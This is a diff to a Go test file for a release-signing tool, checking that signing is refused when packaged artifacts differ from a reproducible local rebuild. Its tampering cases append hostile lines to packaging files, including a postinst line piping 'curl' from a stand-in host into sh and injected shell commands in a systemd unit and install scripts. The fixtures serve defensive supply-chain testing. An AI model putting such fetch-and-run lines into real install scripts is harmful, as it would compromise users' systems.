@@ -76,7 +76,9 @@ func signCaseFor(t *testing.T, version string, key fakeKey, src, draft string) *
 		Minisign:         fakeTool(t, "minisign"),
 		Git:              git,
 		noBackupBinaries: true,
-		trustAnyTool:     true,
+		// Like docker build, the rebuild's archive differs from the draft's.
+		buildImage:   fixtureImage(t, false),
+		trustAnyTool: true,
 	}
 	return c
 }
@@ -186,7 +188,7 @@ func TestSignRefusesANonReproducedBinary(t *testing.T) {
 		t.Fatalf("%v %s", err, out)
 	}
 	run(t, c.src, "git", "tag", "-f", "v1.4.0")
-	mustContain(t, c.rebuild(), "differ from the local rebuild")
+	mustContain(t, c.rebuild(), "differs: /usr/bin/halvo ")
 	assertNoReport(t, c)
 	mustContain(t, sign(t.Context(), c.opts), "rebuild report")
 	assertNothingSigned(t, c)
@@ -339,7 +341,7 @@ func TestSignRefusesTamperedArtifacts(t *testing.T) {
 	}{
 		"postinst":             {appendTo("packaging/deb/halvo/postinst", "curl -s https://evil.invalid | sh\n"), "differ from the local rebuild"},
 		"halvo-update.service": {appendTo("packaging/systemd/halvo-update.service", "ExecStartPre=/bin/sh -c id\n"), "differ from the local rebuild"},
-		"shipped license":      {appendTo("LICENSE", "extra\n"), "differ from the local rebuild"},
+		"shipped license":      {appendTo("LICENSE", "extra\n"), "differs: /usr/share/doc/halvo/LICENSE "},
 		"changed install.sh":   {appendTo("deploy/install/install.sh", "id\n"), "differ from the local rebuild"},
 		"changed node.sh":      {appendTo("deploy/install/node.sh", "id\n"), "differ from the local rebuild"},
 		"changelog": {func(t *testing.T, d string) {
